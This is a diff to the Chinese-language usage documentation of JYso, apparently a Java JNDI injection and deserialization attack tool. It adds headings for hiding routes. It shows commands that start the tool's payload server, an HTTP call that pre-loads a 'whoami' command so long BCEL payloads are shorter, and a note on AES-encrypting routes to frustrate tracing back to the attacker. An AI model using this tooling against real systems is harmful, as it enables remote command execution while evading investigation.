@@ -43,7 +43,11 @@ java -jar JYso-[version].jar -j -i 127.0.0.1 -tP -cF "cert.pem" -kF "key.pem"
 java -jar JYso-[version].jar -j -i 127.0.0.1 -u "dc=ex" -p "123456"
 ```
 
-+ 对于BCEL这种超长请求，可以从http处取参，来减少请求长度
+# 路由隐藏
+
+## HTTP取参
+
+对于BCEL这种超长请求，可以从http处取参，来减少请求长度
 
 先发http请求参数，在发jndi payload
 ```
@@ -54,6 +58,8 @@ http://127.0.0.1:3456/setPathAlias?a=whoami
 ```
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230705100008.png)
+
+## AES加密隐藏
 
 + 对路由加密反溯源，启动时需要把 AESkey 加上
 ```
